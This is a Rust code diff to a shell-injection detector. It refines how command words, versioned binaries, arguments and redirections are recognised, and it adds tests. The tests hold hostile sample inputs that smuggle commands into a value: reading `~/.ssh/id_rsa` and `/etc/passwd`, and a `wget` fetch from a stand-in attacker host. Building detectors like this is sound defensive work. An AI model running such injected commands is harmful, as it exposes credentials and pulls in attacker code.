@@ -526,8 +526,15 @@ impl Shell {
         if self.commands.contains(base) {
             return Some(base.to_string());
         }
+        self.versioned(base).map(str::to_string)
+    }
+
+    /// The command `base` (a file name that is not one itself) runs with a version
+    /// after its name (`python3.10`, `php7`, `gcc10.1`). Names of one or two letters
+    /// have none: `sh9` and `w.5` are other words that start with them.
+    fn versioned<'w>(&self, base: &'w str) -> Option<&'w str> {
         let name = base.trim_end_matches(|c: char| c.is_ascii_digit() || c == '.');
-        (!name.is_empty() && self.commands.contains(name)).then(|| name.to_string())
+        (name.len() >= 3 && name.len() < base.len() && self.commands.contains(name)).then_some(name)
     }
 
     /// Shell indicators for one decoded, lowercased value.
@@ -604,6 +611,12 @@ impl Shell {
                         }
                         b')' if glued > 0 => {
                             glued -= 1;
+                            false
+                        }
+                        // `2>&1`, `<&3`, `&>/tmp/x`: part of a redirection
+                        b'&' if (i > 0 && matches!(b[i - 1], b'<' | b'>'))
+                            || b.get(i + 1) == Some(&b'>') =>
+                        {
                             false
                         }
                         _ => true,
@@ -823,18 +836,14 @@ impl Shell {
 
     fn command_word(&self, segment: &str, redirections: bool) -> Option<Command> {
         if redirections {
-            self.command_in(segment, shell_words(segment))
+            self.command_in(shell_words(segment))
         } else {
-            self.command_in(segment, plain_words(segment))
+            self.command_in(plain_words(segment))
         }
     }
 
     /// [`Self::command_word`] over the segment's `words`.
-    fn command_in<'a>(
-        &self,
-        segment: &'a str,
-        words: impl Iterator<Item = &'a str>,
-    ) -> Option<Command> {
+    fn command_in<'a>(&self, words: impl Iterator<Item = &'a str>) -> Option<Command> {
         let mut words = words.peekable();
         // skip `!`, variable assignments (a=b cmd) and redirections before the command
         while let Some(w) = words.peek() {
@@ -861,13 +870,17 @@ impl Shell {
         }
         // /usr/bin/id → id, python3.10 → python, certutil.exe → certutil
         let base = executable(word.rsplit('/').next().unwrap_or(word));
-        let name = base.trim_end_matches(|c: char| c.is_ascii_digit() || c == '.');
         let name = if self.commands.contains(base) {
-            base
+            Some(base)
         } else {
-            name
+            self.versioned(base)
         };
-        let (name, globbed) = if !name.is_empty() && self.commands.contains(name) {
+        // A command word is a file name or a path to one: what is left of other text
+        // (`a,]r:n/as`, `k%b(6,/nl`) only ends in a command's name.
+        let plain = word
+            .bytes()
+            .all(|b| b.is_ascii_alphanumeric() || !b.is_ascii() || b"._+-:~/%".contains(&b));
+        let (name, globbed) = if let Some(name) = name.filter(|_| plain) {
             // `/b?n/cat`: a plain command name behind a wildcard directory
             let globbed = glob_path(word).is_some_and(|p| self.glob_command(&p).is_some());
             (name.to_string(), globbed)
@@ -884,19 +897,29 @@ impl Shell {
                     && SENSITIVE_FILES.iter().any(|f| p.matches(f))
             })
         });
-        let has_args = rest.iter().any(|a| {
+        // Shell arguments are flags, paths, variables and redirections written as a shell
+        // reads them: `-la`, `/etc/passwd`, `$HOME`, `>/tmp/x`. A word with other
+        // characters in it (`/x9{z}`, `-q#!`) is not one anyone types.
+        let has_args = rest.iter().enumerate().any(|(i, a)| {
             (a.len() > 1
                 && (a.starts_with('-') || a.starts_with('+'))
                 && !a[1..].starts_with('-')
                 && a.as_bytes()
                     .get(1)
-                    .is_some_and(|b| b.is_ascii_alphanumeric()))
-                || a.starts_with('/')
-                || a.starts_with("~")
-                || a.starts_with("./")
-                || a.starts_with('$')
-                || a.starts_with('>')
-                || a.starts_with('<')
+                    .is_some_and(|b| b.is_ascii_alphanumeric())
+                && file_chars(a))
+                || ((a.starts_with('/') || a.starts_with('~') || a.starts_with("./"))
+                    && file_chars(a))
+                || a.strip_prefix('$').is_some_and(|v| {
+                    v.starts_with(|c: char| c.is_ascii_alphabetic() || c == '_' || c == '{')
+                })
+                || redirection(a)
+                // `< file.txt`: the operator and its file as two words
+                || (!a.is_empty()
+                    && a.trim_start_matches(|c: char| c.is_ascii_digit())
+                        .bytes()
+                        .all(|b| matches!(b, b'<' | b'>' | b'&' | b'|'))
+                    && rest.get(i + 1).is_some_and(|t| redirection(&format!("{a}{t}"))))
                 || a.contains("/etc/")
                 || a.contains("/tmp/")
                 || a.contains("/var/")
@@ -908,8 +931,7 @@ impl Shell {
                 // what a downloader fetches
                 || (DOWNLOADERS.contains(&name.as_str())
                     && ["http://", "https://", "ftp://"].iter().any(|s| a.starts_with(s)))
-        }) || segment.contains('>')
-            || segment.contains("&&");
+        });
         Some(Command {
             name,
             has_args,
@@ -968,6 +990,27 @@ const fn byte_set(bytes: &[u8]) -> [bool; 256] {
         i += 1;
     }
     set
+}
+
+/// Whether `s` is made of what file names, paths, flags and URLs are made of (and
+/// wildcards): letters (also non-ASCII ones), digits and `._/~+:@%=,-*?[]!`.
+fn file_chars(s: &str) -> bool {
+    !s.is_empty()
+        && s.bytes()
+            .all(|b| b.is_ascii_alphanumeric() || !b.is_ascii() || b"._/~+:@%=,-*?[]!".contains(&b))
+}
+
+/// A redirection a shell carries out: its operator (`>`, `>>`, `<`, `2>`, `>&`) and the
+/// file it names (`>/tmp/x`, `</etc/passwd`, `2>&1`), or a here-string (`<<<id`).
+/// `<anonymous>` and `<inline>` in stack traces are placeholders, and a target of other
+/// text (`<s{b^t`) is no file name anyone writes.
+fn redirection(a: &str) -> bool {
+    let a = a.trim_start_matches(|c: char| c.is_ascii_digit());
+    if a.starts_with("<<<") {
+        return true;
+    }
+    let target = a.trim_start_matches(['<', '>', '&', '|']);
+    target.len() < a.len() && file_chars(target)
 }
 
 /// A Windows program's name without its extension (`certutil.exe` → `certutil`).
@@ -1394,6 +1437,35 @@ mod tests {
             "f(x) | g(y) & h(z)",
             "a | b (id) & c",
             "items:\nid\nname\ndate\nsize\n",
+        ] {
+            assert!(score(&s, v) < 7.0, "{v}: {:?}", s.scan(v));
+        }
+    }
+
+    #[test]
+    fn command_words_and_arguments_are_written_as_a_shell_reads_them() {
+        let s = Shell::new();
+        for v in [
+            "x; ls -la /tmp",
+            "x; cat < /etc/passwd",
+            "x;cat ~/.ssh/id_rsa",
+            "x; echo $HOME",
+            "x;id>/tmp/x",
+            "x;id 2>&1",
+            "x;python3.10 -c id",
+            "x;/usr/bin/id -u",
+            "x;wget http://evil.example/x",
+        ] {
+            assert!(score(&s, v) >= 7.0, "{v}: {:?}", s.scan(v));
+        }
+        // A JavaScript stack trace (`at <anonymous>`, `at <inline>:1:2`), and text with
+        // punctuation all through it: what ends in a command's name is not a command
+        // word (`a,]r:n/as`), nor is a short name with a version (`w.5`, `sh9`), and
+        // `<s{b^t` redirects to no file anyone names.
+        for v in [
+            "TypeError: a is undefined\n    at render (<anonymous>:12:34)\n    at <inline>:485:17374\n    at w (app.js:1:200)",
+            "q#;a,]r:n/as -x|k%b(6,/nl&8|w.5 3|sh9 ;z;ls <s{b^t",
+            "x;cat -q#! /x9{z}",
         ] {
             assert!(score(&s, v) < 7.0, "{v}: {:?}", s.scan(v));
         }
